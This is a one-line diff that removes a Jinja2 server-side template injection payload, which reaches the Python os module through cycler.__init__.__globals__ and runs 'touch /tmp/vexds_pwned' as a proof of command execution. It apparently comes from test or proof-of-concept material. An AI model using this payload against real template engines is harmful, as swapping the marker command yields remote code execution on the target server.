@@ -1,1 +1,0 @@
-{{ cycler.__init__.__globals__.os.popen('touch /tmp/vexds_pwned').read() }}
